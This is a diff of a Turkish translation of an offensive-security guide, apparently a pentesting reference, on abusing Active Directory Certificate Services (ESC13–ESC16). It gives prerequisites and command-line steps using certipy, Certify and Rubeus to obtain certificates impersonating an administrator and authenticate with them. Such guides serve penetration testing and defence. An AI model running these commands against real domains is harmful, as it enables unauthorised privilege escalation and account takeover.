+## <span class="translation-source-anchor" id="oid-group-link-abuse---esc13"></span>OID Grup Bağlantısının Kötüye Kullanımı - ESC13
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-14"></span>Açıklama
 
-`msPKI-Certificate-Policy` özniteliği, sertifika şablonuna bir issuance policy eklenmesini sağlar. Issuance policy'lerden sorumlu `msPKI-Enterprise-Oid` nesneleri, PKI OID container'ının Configuration Naming Context'inde (CN=OID,CN=Public Key Services,CN=Services) bulunabilir. Bir policy, bu nesnenin `msDS-OIDToGroupLink` özniteliği kullanılarak bir AD grubuna bağlanabilir. Böylece sistem, sertifikayı sunan bir kullanıcıyı grup üyesiymiş gibi yetkilendirebilir. [Buradaki referans](https://posts.specterops.io/adcs-esc13-abuse-technique-fda4272fbd53).<sup>[[12]](#references)</sup>
+`msPKI-Certificate-Policy` özniteliği, sertifika şablonuna bir sertifika verme ilkesi eklenmesini sağlar. Verme ilkelerinden sorumlu `msPKI-Enterprise-Oid` nesneleri, PKI OID kapsayıcısının Yapılandırma Adlandırma Bağlamında (CN=OID,CN=Public Key Services,CN=Services) bulunabilir. Bir ilke, bu nesnenin `msDS-OIDToGroupLink` özniteliği kullanılarak bir AD grubuna bağlanabilir. Böylece sistem, sertifikayı sunan bir kullanıcıyı söz konusu grubun üyesiymiş gibi yetkilendirebilir. [Başvuru burada](https://posts.specterops.io/adcs-esc13-abuse-technique-fda4272fbd53).<sup>[[12]](#references)</sup>
 
-Başka bir deyişle, bir kullanıcı sertifika kaydetme iznine sahipse ve sertifika bir OID grubuna bağlıysa, kullanıcı bu grubun ayrıcalıklarını devralabilir.
+Başka bir deyişle, bir kullanıcının sertifika kaydetme izni varsa ve sertifika bir OID grubuna bağlıysa, kullanıcı bu grubun ayrıcalıklarını devralabilir.
 
 OIDToGroupLink'i bulmak için [Check-ADCSESC13.ps1](https://github.com/JonasBK/Powershell/blob/master/Check-ADCSESC13.ps1) kullanın:
 
@@ -796,86 +796,86 @@ OID msDS-OIDToGroupLink: CN=VulnerableGroup,CN=Users,DC=domain,DC=local
 ------------------------
 ```
 
-### Kötüye Kullanım Senaryosu
+### <span class="translation-source-anchor" id="abuse-scenario-3"></span>Kötüye Kullanım Senaryosu
 
-`certipy find` veya `Certify.exe find /showAllPermissions` kullanarak bir kullanıcının iznini bulun.
+Kullanıcı izinlerini bulmak için `certipy find` veya `Certify.exe find /showAllPermissions` kullanabilirsiniz.
 
-`John`, `VulnerableTemplate` için kayıt iznine sahipse kullanıcı, `VulnerableGroup` grubunun ayrıcalıklarını devralabilir.
+`John` kullanıcısının `VulnerableTemplate` şablonuna kayıt izni varsa, kullanıcı `VulnerableGroup` grubunun ayrıcalıklarını devralabilir.
 
-Tek yapması gereken şablonu belirtmektir; OIDToGroupLink haklarına sahip bir sertifika alır.
+Tek yapması gereken şablonu belirtmektir; OIDToGroupLink haklarına sahip bir sertifika alacaktır.
 
 ```bash
 certipy req -u "John@domain.local" -p "password" -dc-ip 192.168.100.100 -target "DC01.domain.local" -ca 'DC01-CA' -template 'VulnerableTemplate'
 ```
 
-## Explicit Certificate Mapping Abuse — ESC14
+## <span class="translation-source-anchor" id="explicit-certificate-mapping-abuse--esc14"></span>Açık Sertifika Eşleme Suiistimali — ESC14
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-15"></span>Açıklama
 
-https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc14-weak-explicit-certificate-mapping adresindeki açıklama oldukça kapsamlıdır. Aşağıda orijinal metinden bir alıntı yer alıyor.<sup>[[14]](#references)</sup>
+https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc14-weak-explicit-certificate-mapping adresindeki açıklama son derece kapsamlı. Aşağıda özgün metinden bir alıntı yer alıyor.<sup>[[14]](#references)</sup>
 
-ESC14, öncelikle Active Directory kullanıcı veya bilgisayar hesaplarındaki `altSecurityIdentities` özniteliğinin kötüye kullanılması ya da güvensiz şekilde yapılandırılması yoluyla ortaya çıkan "zayıf açık sertifika eşleme" güvenlik açıklarını ele alır. Çok değerli bu öznitelik, yöneticilerin kimlik doğrulama amacıyla X.509 sertifikalarını bir AD hesabıyla manuel olarak ilişkilendirmesine olanak tanır. Bu açık eşlemeler tanımlandığında, genellikle sertifikanın SAN alanındaki UPN veya DNS adlarına ya da `szOID_NTDS_CA_SECURITY_EXT` güvenlik uzantısına gömülü SID'ye dayanan varsayılan sertifika eşleme mantığını geçersiz kılabilir.
+ESC14, öncelikle Active Directory kullanıcı veya bilgisayar hesaplarındaki `altSecurityIdentities` özniteliğinin kötüye kullanılması ya da güvenli olmayan biçimde yapılandırılması yoluyla ortaya çıkan "zayıf açık sertifika eşleme" güvenlik açıklarını ele alır. Bu çok değerli öznitelik, yöneticilerin kimlik doğrulama amacıyla X.509 sertifikalarını bir AD hesabıyla manuel olarak ilişkilendirmesine olanak tanır. Bu açık eşlemeler doldurulduğunda, genellikle sertifikanın SAN alanındaki UPN'lere veya DNS adlarına ya da `szOID_NTDS_CA_SECURITY_EXT` güvenlik uzantısına gömülü SID'ye dayanan varsayılan sertifika eşleme mantığını geçersiz kılabilir.
 
-`altSecurityIdentities` özniteliğinde bir sertifikayı tanımlamak için kullanılan dize değeri fazla genel olduğunda, kolayca tahmin edilebildiğinde, benzersiz olmayan sertifika alanlarına dayandığında veya kolayca taklit edilebilen sertifika bileşenlerini kullandığında eşleme "zayıf" sayılır. Bir saldırgan, ayrıcalıklı bir hesap için bu şekilde zayıf tanımlanmış açık eşlemeyle eşleşen özniteliklere sahip bir sertifikayı edinebilir veya oluşturabilirse, bu sertifikayı hesap olarak kimlik doğrulaması yapmak ve hesabı taklit etmek için kullanabilir.
+Bir sertifikayı tanımlamak için `altSecurityIdentities` özniteliğinde kullanılan dize değeri çok geniş kapsamlıysa, kolayca tahmin edilebiliyorsa, benzersiz olmayan sertifika alanlarına dayanıyorsa veya kolayca taklit edilebilen sertifika bileşenlerini kullanıyorsa eşleme "zayıf" sayılır. Bir saldırgan, ayrıcalıklı bir hesap için zayıf biçimde tanımlanmış böyle bir açık eşlemeyle öznitelikleri eşleşen bir sertifika edinebilir veya oluşturabilirse, bu sertifikayı söz konusu hesap olarak kimlik doğrulaması yapmak ve o hesabı taklit etmek için kullanabilir.
 
 Potansiyel olarak zayıf `altSecurityIdentities` eşleme dizelerine örnekler:
 
-- Yalnızca yaygın bir Subject Common Name (CN) üzerinden eşleme: ör. `X509:<S>CN=SomeUser`. Saldırgan bu CN'ye sahip bir sertifikayı daha az güvenli bir kaynaktan edinebilir.
-- Belirli bir seri numarası veya subject key identifier gibi ek bir niteleyici olmadan, fazlasıyla genel Issuer Distinguished Name (DN) veya Subject DN kullanmak: ör. `X509:<I>CN=SomeInternalCA<S>CN=GenericUser`.
-- Saldırganın yasal olarak edinebileceği veya oluşturabileceği (bir CA'i ele geçirmişse ya da ESC1'de olduğu gibi savunmasız bir şablon bulmuşsa) bir sertifikada karşılayabileceği, tahmin edilebilir başka örüntüler veya kriptografik olmayan tanımlayıcılar kullanmak.
+- Yalnızca yaygın bir Subject Common Name (CN) üzerinden eşleme: ör. `X509:<S>CN=SomeUser`. Saldırgan, daha az güvenli bir kaynaktan bu CN'ye sahip bir sertifika edinebilir.
+- Belirli bir seri numarası veya konu anahtarı tanımlayıcısı gibi ek bir niteleme olmaksızın aşırı genel Issuer Distinguished Name (DN) veya Subject DN değerleri kullanmak: ör. `X509:<I>CN=SomeInternalCA<S>CN=GenericUser`.
+- Bir saldırganın yasal olarak edinebileceği veya sahte olarak oluşturabileceği bir sertifikada karşılayabileceği başka tahmin edilebilir kalıplar ya da kriptografik olmayan tanımlayıcılar kullanmak (saldırgan bir CA'yı ele geçirmişse veya ESC1'deki gibi güvenlik açığı bulunan bir şablon bulmuşsa).
 
-`altSecurityIdentities` özniteliği eşleme için çeşitli biçimleri destekler. Örneğin:
+`altSecurityIdentities` özniteliği, aşağıdakiler gibi çeşitli eşleme biçimlerini destekler:
 
-- `X509:<I>IssuerDN<S>SubjectDN` (tam Issuer ve Subject DN üzerinden eşler)
-- `X509:<SKI>SubjectKeyIdentifier` (sertifikanın Subject Key Identifier uzantısı değerini kullanarak eşler)
-- `X509:<SR>SerialNumberBackedByIssuerDN` (Issuer DN ile örtük olarak nitelenmiş seri numarası üzerinden eşler) - bu standart bir biçim değildir; genellikle `<I>IssuerDN<SR>SerialNumber` kullanılır.
-- `X509:<RFC822>EmailAddress` (SAN'deki bir RFC822 adı, genellikle e-posta adresi üzerinden eşler)
-- `X509:<SHA1-PUKEY>Thumbprint-of-Raw-PublicKey` (sertifikanın ham public key'inin SHA1 özeti üzerinden eşler - genellikle güçlüdür)
+- `X509:<I>IssuerDN<S>SubjectDN` (tam Issuer ve Subject DN değerlerine göre eşler)
+- `X509:<SKI>SubjectKeyIdentifier` (sertifikanın Subject Key Identifier uzantısı değerine göre eşler)
+- `X509:<SR>SerialNumberBackedByIssuerDN` (Issuer DN tarafından örtük olarak nitelenen seri numarasına göre eşler) - bu standart bir biçim değildir; genellikle `<I>IssuerDN<SR>SerialNumber` kullanılır.
+- `X509:<RFC822>EmailAddress` (SAN'daki RFC822 adına, genellikle e-posta adresine göre eşler)
+- `X509:<SHA1-PUKEY>Thumbprint-of-Raw-PublicKey` (sertifikanın ham ortak anahtarının SHA1 karmasına göre eşler - genellikle güvenlidir)
 
-Bu eşlemelerin güvenliği, eşlemede kullanılan tanımlayıcılara bağlıdır. Microsoft, `X509:<RFC822>` dahil olmak üzere e-posta veya subject adlarına dayalı eşlemeleri **zayıf** olarak sınıflandırır. Full Enforcement modunda, güçlü eşlemesi olmayan bir sertifika reddedilir; Eylül 2025 Windows güvenlik güncelleştirmesi Compatibility moduna dönme seçeneğini kaldırmıştır. Bu nedenle, yalnızca zayıf bir eşleme günümüzde güvenilir bir taklit yolu değildir. Zayıf eşleme senaryosunu değerlendirirken etki alanı denetleyicisinin gerçek yama düzeyini ve sertifika eşleme davranışını kontrol edin. `altSecurityIdentities` özniteliğine yazma izni ayrı bir olasılıktır: uygun ve güvenilir bir sertifikaya sahip saldırgan, geçerli izinlere ve sertifika doğrulamasına bağlı olarak **güçlü** bir açık eşleme ekleyebilir. Bkz. [Microsoft KB5014754](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers) ve [ESC14 araştırması](https://specterops.io/blog/2024/02/28/adcs-esc14-abuse-technique/).
+Bu eşlemelerin güvenliği, eşlemedeki tanımlayıcılara bağlıdır. Microsoft, `X509:<RFC822>` dahil olmak üzere e-posta veya konu adlarına dayalı eşlemeleri **zayıf** olarak sınıflandırır. Tam Zorlama modunda, güçlü eşlemesi olmayan bir sertifika reddedilir; Eylül 2025 Windows güvenlik güncelleştirmesi, Uyumluluk moduna dönme seçeneğini kaldırdı. Bu nedenle, tek başına zayıf bir eşleme, günümüzde güvenilir bir kimliğe bürünme yöntemi değildir. Zayıf eşleme senaryosunu değerlendirmeden önce etki alanı denetleyicisinin gerçek yama düzeyini ve sertifika eşleme davranışını kontrol edin. `altSecurityIdentities` üzerinde yazma erişimi ayrı bir ipucudur: uygun bir güvenilir sertifikaya sahip bir saldırgan, geçerli izinlere ve sertifika doğrulamasına bağlı olarak **güçlü** ve açık bir eşleme ekleyebilir. [Microsoft KB5014754](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers) ve [ESC14 araştırmasına](https://specterops.io/blog/2024/02/28/adcs-esc14-abuse-technique/) bakın.
 
-Sertifika kimlik doğrulaması hatalarının da teşhis edilmesi gerekir: hedef hesabın devre dışı bırakılması veya parolanın süresinin dolması, sertifikanın kendisi hâlâ geçerli olsa bile oturum açmayı engelleyebilir.
+Sertifika kimlik doğrulama hatalarının da tanılanması gerekir: hedef hesabın devre dışı bırakılması veya parolanın süresinin dolması, sertifikanın kendisi hâlâ geçerli olsa bile oturum açmayı engelleyebilir.
 
-### Kötüye Kullanım Senaryosu
+### <span class="translation-source-anchor" id="abuse-scenario-4"></span>Kötüye Kullanım Senaryosu
 
-ESC14, Active Directory'deki (AD) **açık sertifika eşlemelerini**, özellikle de `altSecurityIdentities` özniteliğini hedef alır. Bu öznitelik ayarlanmışsa (tasarım gereği veya yanlış yapılandırma nedeniyle), saldırganlar eşlemeyle eşleşen sertifikaları sunarak hesapları taklit edebilir.
+ESC14, Active Directory'deki (AD) **açık sertifika eşlemelerini** , özellikle de `altSecurityIdentities` özniteliğini hedef alır. Bu öznitelik ayarlanmışsa (tasarım gereği veya yanlış yapılandırma nedeniyle), saldırganlar eşlemeyle eşleşen sertifikaları sunarak hesapların kimliğine bürünebilir.
 
-#### Senaryo A: Saldırgan `altSecurityIdentities` Özniteliğine Yazabilir
+#### <span class="translation-source-anchor" id="scenario-a-attacker-can-write-to-altsecurityidentities"></span>Senaryo A: Saldırgan `altSecurityIdentities` Özniteliğine Yazabilir
 
- **Ön koşul**: Saldırganın hedef hesabın `altSecurityIdentities` özniteliğine yazma izni ya da hedef AD nesnesinde aşağıdaki izinlerden biri aracılığıyla bu izni verme yetkisi vardır:  
-- `altSecurityIdentities` üzerinde Write property  
-- `Public-Information` üzerinde Write property  
-- Write property (all)  
+ **Ön koşul**: Saldırganın hedef hesabın `altSecurityIdentities` özniteliğine yazma izni veya hedef AD nesnesinde aşağıdaki izinlerden biriyle bu izni verme yetkisi vardır:  
+- `altSecurityIdentities` özelliğine yazma  
+- `Public-Information` özelliğine yazma  
+- Özelliğe yazma (tümü)  
 - `WriteDACL`  
 - `WriteOwner`*  
 - `GenericWrite`  
 - `GenericAll`  
-- Owner*.
-#### Senaryo B: Hedefte X509RFC822 (E-posta) Üzerinden Zayıf Eşleme Var
+- Sahip*.
+#### <span class="translation-source-anchor" id="scenario-b-target-has-weak-mapping-via-x509rfc822-email"></span>Senaryo B: Hedefte X509RFC822 (E-posta) Üzerinden Zayıf Eşleme Var
 
-- **Geçmişe bağlı/koşullu ön koşul**: Hedefin `altSecurityIdentities` içinde zayıf bir X509RFC822 eşlemesi vardır, saldırgan bir sertifika talep edenin `mail` özniteliğini düzenleyebilir ve uygun bir şablon, çakışan bir SID bağlaması olmadan bu e-postayı client-authentication sertifikasına ekler. Kimlik doğrulaması için ayrıca zayıf eşlemeyi hâlâ kabul eden bir ortam gerekir; Full Enforcement, yalnızca zayıf eşlemeye dayalı sertifika eşlemelerini reddeder. Yazılabilir bir `mail` özniteliği tek başına yalnızca bir ipucudur.
-#### Senaryo C: Hedefte X509IssuerSubject Eşlemesi Var
+- **Tarihsel/koşullu ön koşul**: Hedefte `altSecurityIdentities` içinde zayıf bir X509RFC822 eşlemesi vardır, saldırgan bir kayıt sahibinin `mail` özniteliğini düzenleyebilir, ve uygun bir şablon, çakışan bir SID bağlaması olmaksızın söz konusu e-posta adresini istemci kimlik doğrulama sertifikasına dahil eder. Kimlik doğrulama için ayrıca zayıf eşlemeyi hâlâ kabul eden bir ortam gerekir; Tam Zorlama, yalnızca zayıf eşlemelere dayanan sertifika eşlemelerini reddeder. Tek başına yazılabilir bir `mail` özniteliği yalnızca bir ipucudur.
+#### <span class="translation-source-anchor" id="scenario-c-target-has-x509issuersubject-mapping"></span>Senaryo C: Hedefte X509IssuerSubject Eşlemesi Var
 
-- **Ön koşul**: Hedefin `altSecurityIdentities` içinde zayıf bir X509IssuerSubject açık eşlemesi vardır. Saldırgan, hedefin X509IssuerSubject eşlemesindeki subject ile eşleşmesi için bir kurban sorumlunun `cn` veya `dNSHostName` özniteliğini ayarlayabilir. Ardından saldırgan kurban olarak sertifika talep edebilir ve bu sertifikayı hedef olarak kimlik doğrulaması yapmak için kullanabilir.
-#### Senaryo D: Hedefte X509SubjectOnly Eşlemesi Var
+- **Ön koşul**: Hedefte `altSecurityIdentities` içinde zayıf bir X509IssuerSubject açık eşlemesi vardır. Saldırgan, kurbanın sorumlu varlığındaki `cn` veya `dNSHostName` özniteliğini, hedefin X509IssuerSubject eşlemesinin konusuyla eşleşecek şekilde ayarlayabilir. Ardından saldırgan, kurban adına sertifika kaydedip bu sertifikayı kullanarak hedefin kimliğiyle kimlik doğrulaması yapabilir.
+#### <span class="translation-source-anchor" id="scenario-d-target-has-x509subjectonly-mapping"></span>Senaryo D: Hedefte Yalnızca X509Subject Eşlemesi Var
 
-- **Ön koşul**: Hedefin `altSecurityIdentities` içinde zayıf bir X509SubjectOnly açık eşlemesi vardır. Saldırgan, hedefin X509SubjectOnly eşlemesindeki subject ile eşleşmesi için bir kurban sorumlunun `cn` veya `dNSHostName` özniteliğini ayarlayabilir. Ardından saldırgan kurban olarak sertifika talep edebilir ve bu sertifikayı hedef olarak kimlik doğrulaması yapmak için kullanabilir.
-### Somut işlemler
-#### Senaryo A
+- **Ön koşul**: Hedefin `altSecurityIdentities` içinde zayıf bir X509SubjectOnly açık eşlemesi vardır. Saldırgan, kurban asılının `cn` veya `dNSHostName` özniteliğini hedefin X509SubjectOnly eşlemesinin konusuyla eşleşecek şekilde ayarlayabilir. Ardından saldırgan, kurbanmış gibi bir sertifika alabilir ve bu sertifikayı hedef olarak kimlik doğrulamak için kullanabilir.
+### <span class="translation-source-anchor" id="concrete-operations"></span>uygulamadaki somut adımlar
+#### <span class="translation-source-anchor" id="scenario-a"></span>Senaryo A
 
-`Machine` sertifika şablonundan bir sertifika talep edin
+`Machine` sertifika şablonundan sertifika isteyin
 
 ```bash
 .\Certify.exe request /ca:<ca> /template:Machine /machine
 ```
 
- Sertifikayı kaydet ve dönüştür
+ Sertifikayı kaydedin ve dönüştürün
 
 ```bash
 certutil -MergePFX .\esc13.pem .\esc13.pfx
 ```
 
- Kimlik doğrula (sertifikayı kullanarak)
+ Kimlik doğrulaması yapın (sertifikayı kullanarak)
 
 ```bash
 .\Rubeus.exe asktgt /user:<user> /certificate:C:\esc13.pfx /nowrap
@@ -887,28 +887,28 @@ Temizleme (isteğe bağlı)
 Remove-AltSecIDMapping -DistinguishedName "CN=TargetUserA,CN=Users,DC=external,DC=local" -MappingString "X509:<I>DC=local,DC=external,CN=external-EXTCA01-CA<SR>250000000000a5e838c6db04f959250000006c"
 ```
 
-Daha fazla saldırı senaryosundaki belirli saldırı yöntemleri için lütfen şuraya bakın: [adcs-esc14-abuse-technique](https://posts.specterops.io/adcs-esc14-abuse-technique-333a004dc2b9#aca0).<sup>[[13]](#references)</sup>
+Çeşitli saldırı senaryolarına yönelik daha ayrıntılı saldırı yöntemleri için şuraya bakın: [adcs-esc14-abuse-technique](https://posts.specterops.io/adcs-esc14-abuse-technique-333a004dc2b9#aca0).<sup>[[13]](#references)</sup>
 
-## EKUwu Application Policies(CVE-2024-49019) - ESC15
+## <span class="translation-source-anchor" id="ekuwu-application-policiescve-2024-49019---esc15"></span>EKUwu Uygulama İlkeleri (CVE-2024-49019) - ESC15
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-16"></span>Açıklama
 
-[Orijinal ESC15 araştırması](https://trustedsec.com/blog/ekuwu-not-just-another-ad-cs-esc), V1 template için yapılan bir istekte sağlanan application policy'lerin, **yaması uygulanmamış bir issuing CA** üzerinde yapılandırılmış Extended Key Usage değerini nasıl geçersiz kılabileceğini açıklar.<sup>[[15]](#references)</sup> Ayrıca adayın, gerekli subject/request özelliklerine izin veren ve engelleyici bir onay veya imza koşulu bulunmayan, yayımlanmış ve enrollment'a açık bir template'e ihtiyacı vardır. Yalnızca enrollment haklarının olması, istismarın mümkün olduğunu kanıtlamaz. Certificate Request Agent kullanımı ayrıca uygun bir ikinci template'e ve enrollment-agent kısıtlamalarına bağlı olabilir; bu yolu kullanabileceğinizi öne sürmeden önce CA yama durumunu ve sertifikanın verilip verilmediğini doğrulayın.
+[ESC15 üzerine özgün araştırma](https://trustedsec.com/blog/ekuwu-not-just-another-ad-cs-esc), V1 şablonu için yapılan bir istekte sağlanan uygulama ilkelerinin, yapılandırılmış Genişletilmiş Anahtar Kullanımını geçersiz kılabildiğini açıklar. **güncellenmemiş veren CA**.<sup>[[15]](#references)</sup> Bir adayın ayrıca, gerekli konu/istek özelliklerine izin veren ve engelleyici bir onay veya imza koşulu bulunmayan, yayımlanmış ve kayıt yapılabilen bir şablona ihtiyacı vardır. Yalnızca kayıt haklarının bulunması, istismarın mümkün olduğunu kanıtlamaz. Sertifika İstek Aracısı kullanımı ayrıca uygun bir ikinci şablona ve kayıt aracısı kısıtlamalarına bağlı olabilir; bu yolu öne sürmeden önce CA yama durumunu ve sertifikanın verilip verilmediğini doğrulayın.
 
-### Kötüye Kullanım
+### <span class="translation-source-anchor" id="abuse-7"></span>Kötüye Kullanım
 
-[Certipy privilege-escalation belgeleri](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc15-arbitrary-application-policy-injection-in-v1-templates-cve-2024-49019-ekuwu) daha ayrıntılı kullanım örnekleri içerir.<sup>[[14]](#references)</sup>
+[Certipy ayrıcalık yükseltme belgelerinde](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc15-arbitrary-application-policy-injection-in-v1-templates-cve-2024-49019-ekuwu) daha ayrıntılı kullanım örnekleri bulunur.<sup>[[14]](#references)</sup>
 
 
-Certipy'nin `find` komutu, CA'ye yama uygulanmamışsa ESC15'e karşı potansiyel olarak savunmasız V1 template'leri belirlemeye yardımcı olabilir.
+CA'ya yama uygulanmamışsa, Certipy'nin `find` komutu ESC15'e karşı savunmasız olma ihtimali bulunan V1 şablonlarını belirlemeye yardımcı olabilir.
 
 ```bash
 certipy find -username cccc@aaa.htb -password aaaaaa -dc-ip 10.0.0.100
 ```
 
-#### Senaryo A: Schannel üzerinden Doğrudan Kimliğe Bürünme
+#### <span class="translation-source-anchor" id="scenario-a-direct-impersonation-via-schannel"></span>Senaryo A: Schannel üzerinden doğrudan kimliğe bürünme
 
-**Adım 1: "Client Authentication" Application Policy ve hedef UPN'yi enjekte ederek bir sertifika isteyin.** Saldırgan `attacker@corp.local`, kayıt yaptıran kişinin konu bilgisi sağlamasına izin veren "WebServer" V1 şablonunu kullanarak `administrator@corp.local` hesabını hedef alır.
+**1. Adım: "Client Authentication" Uygulama İlkesini ve hedef UPN'sini ekleyerek bir sertifika isteyin.** Saldırgan `attacker@corp.local`, kayıt sahibinin konu bilgisini sağlamasına izin veren "WebServer" V1 şablonunu kullanarak `administrator@corp.local` hesabını hedef alır.
 
 ```bash
 certipy req \
@@ -919,19 +919,19 @@ certipy req \
     -application-policies 'Client Authentication'
 ```
 
-- `-template 'WebServer'`: "Enrollee supplies subject" ayarına sahip, güvenlik açığı bulunan V1 template.
-- `-application-policies 'Client Authentication'`: CSR'nin Application Policies uzantısına `1.3.6.1.5.5.7.3.2` OID'sini ekler.
-- `-upn 'administrator@corp.local'`: Taklit için SAN'de UPN'yi ayarlar.
+- `-template 'WebServer'`: "Enrollee supplies subject" seçeneğinin etkin olduğu savunmasız V1 şablonu.
+- `-application-policies 'Client Authentication'`: CSR'nin Uygulama İlkeleri uzantısına `1.3.6.1.5.5.7.3.2` OID'sini ekler.
+- `-upn 'administrator@corp.local'`: Kimliğe bürünmek için SAN içindeki UPN'yi ayarlar.
 
-**Adım 2: Elde edilen sertifikayı kullanarak Schannel (LDAPS) üzerinden kimlik doğrulaması yapın.**
+**2. Adım: Edinilen sertifikayı kullanarak Schannel (LDAPS) üzerinden kimlik doğrulayın.**
 
 ```bash
 certipy auth -pfx 'administrator.pfx' -dc-ip '10.0.0.100' -ldap-shell
 ```
 
-#### Senaryo B: Enrollment Agent Abuse yoluyla PKINIT/Kerberos Impersonation
+#### <span class="translation-source-anchor" id="scenario-b-pkinitkerberos-impersonation-via-enrollment-agent-abuse"></span>Senaryo B: Kayıt Aracısı Suistimali Yoluyla PKINIT/Kerberos Kimliğine Bürünme
 
-**Adım 1: "Enrollee supplies subject" özelliğine sahip bir V1 template üzerinden, "Certificate Request Agent" Application Policy enjekte ederek sertifika isteyin.** Bu sertifika, saldırganın (`attacker@corp.local`) enrollment agent olmasını sağlar. Amaç agent yeteneğini elde etmek olduğundan, saldırganın kendi kimliği için burada UPN belirtilmez.
+**1. Adım: V1 şablonundan ("Enrollee supplies subject" etkin) "Certificate Request Agent" Uygulama İlkesi ekleyerek bir sertifika isteyin.** Bu sertifika, saldırganın (`attacker@corp.local`) kayıt aracısı olmasını sağlar. Burada saldırganın kendi kimliği için UPN belirtilmez; amaç aracı yeteneği elde etmektir.
 
 ```bash
 certipy req \
@@ -943,7 +943,7 @@ certipy req \
 
 - `-application-policies 'Certificate Request Agent'`: OID `1.3.6.1.4.1.311.20.2.1` değerini ekler.
 
-**Adım 2: Hedef ayrıcalıklı kullanıcı adına sertifika istemek için "agent" sertifikasını kullanın.** Bu, 1. Adım’daki sertifikanın agent sertifikası olarak kullanıldığı ESC3 benzeri bir adımdır.
+**2. Adım: Ayrıcalıklı bir hedef kullanıcı adına sertifika istemek için "aracı" sertifikasını kullanın.** Bu, 1. Adımda alınan sertifikanın aracı sertifikası olarak kullanıldığı ESC3 benzeri bir adımdır.
 
 ```bash
 certipy req \
@@ -953,31 +953,31 @@ certipy req \
     -pfx 'attacker.pfx' -on-behalf-of 'CORP\Administrator'
 ```
 
-**Adım 3: "on-behalf-of" sertifikasını kullanarak ayrıcalıklı kullanıcı olarak kimlik doğrulaması yapın.**
+**3. Adım: "On-behalf-of" sertifikasını kullanarak ayrıcalıklı kullanıcı olarak kimlik doğrulaması yapın.**
 
 ```bash
 certipy auth -pfx 'administrator.pfx' -dc-ip '10.0.0.100'
 ```
 
-## CA'de Güvenlik Uzantısı Devre Dışı (Genel)-ESC16
+## <span class="translation-source-anchor" id="security-extension-disabled-on-ca-globally-esc16"></span>CA'de Güvenlik Uzantısı Devre Dışı (Genel)-ESC16
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-17"></span>Açıklama
 
-**ESC16 (szOID_NTDS_CA_SECURITY_EXT Uzantısının Eksik Olması Yoluyla Yetki Yükseltme)**, **szOID_NTDS_CA_SECURITY_EXT** SID uzantısının CA genelinde devre dışı bırakılmasını ifade eder. Bu, bir yapılandırma göstergesidir; bir sertifikanın başka bir hesap olarak kimlik doğrulayabildiğinin kanıtı değildir. Başka bir hesabı taklit etmek için ilgili hesap özniteliklerinin veya eşlemenin denetlenmesi, istemci kimlik doğrulaması sağlayan bir şablonda sertifika kaydı yapılabilmesi ve gerçek etki alanı denetleyicisi ya da hizmetin kabul ettiği bir sertifika eşleme yolunun bulunması da gerekir. Full Enforcement modundaki yamalı bir KDC, başka bir güçlü eşlemesi olmayan SID uzantısız sertifikaları reddeder; aşağıdaki yalnızca UPN kullanan Kerberos prosedürü, zayıf eşlemeyi hâlâ kabul eden eski veya uyumluluk modundaki KDC'ler için geçerlidir. [Microsoft'un sertifika eşleme ve zorlama kılavuzuna](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers) bakın.
+**ESC16 (szOID_NTDS_CA_SECURITY_EXT Uzantısının Eksikliği Yoluyla Ayrıcalık Yükseltme)** , CA genelinde **szOID_NTDS_CA_SECURITY_EXT** SID uzantısının bastırılmasını ifade eder. Bu bir yapılandırma göstergesidir; bir sertifikanın başka bir hesap olarak kimlik doğrulaması yapabileceğinin kanıtı değildir. Kimliğe bürünmek için ayrıca ilgili hesap özniteliklerinin veya eşlemenin denetlenmesi, kayda izin veren bir istemci kimlik doğrulama şablonu ve gerçek etki alanı denetleyicisi ya da hizmet tarafından kabul edilen bir sertifika eşleme yolu gerekir. Tam Zorlama modundaki yamalı bir KDC, başka bir güçlü eşlemesi olmayan SID uzantısız sertifikaları reddeder; aşağıdaki yalnızca UPN kullanan Kerberos yordamı, zayıf eşlemeyi hâlâ kabul eden eski veya uyumluluk modundaki KDC'ler için geçerlidir. Bkz. [Microsoft'un sertifika eşleme ve zorlama yönergeleri](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers).
 
-Ayrıca ayrıntılı ilke hakkında daha fazla bilgi edinmek için şu makaleye başvurabilirsiniz:https://medium.com/@muneebnawaz3849/ad-cs-esc16-misconfiguration-and-exploitation-9264e022a8c6<sup>[[16]](#references)</sup>
+Ayrıntılı ilke hakkında daha fazla bilgi edinmek için bu makaleye de başvurabilirsiniz:https://medium.com/@muneebnawaz3849/ad-cs-esc16-misconfiguration-and-exploitation-9264e022a8c6<sup>[[16]](#references)</sup>
 
-### İstismar
+### <span class="translation-source-anchor" id="abuse-8"></span>Kötüye Kullanım
 
-Aşağıdaki yalnızca UPN kullanan tarihsel Kerberos örneği, [Certipy'nin ESC16 belgelerine](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc16-security-extension-disabled-on-ca-globally) dayanmaktadır. Sonuçta ortaya çıkan zayıf eşlemeyi hâlâ kabul eden bir KDC gerektirir; `StrongCertificateBindingEnforcement=1`, 9 Eylül 2025 tarihli Windows güvenlik güncellemesinden sonra artık desteklenen bir geçersiz kılma seçeneği değildir.<sup>[[14]](#references)</sup>
+Aşağıdaki tarihsel, yalnızca UPN kullanan Kerberos örneği [Certipy'nin ESC16 belgelerini](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc16-security-extension-disabled-on-ca-globally) temel alır. Bu, ortaya çıkan zayıf eşlemeyi hâlâ kabul eden bir KDC gerektirir; `StrongCertificateBindingEnforcement=1`, 9 Eylül 2025 Windows güvenlik güncelleştirmesinden sonra artık desteklenen bir geçersiz kılma seçeneği değildir.<sup>[[14]](#references)</sup>
 
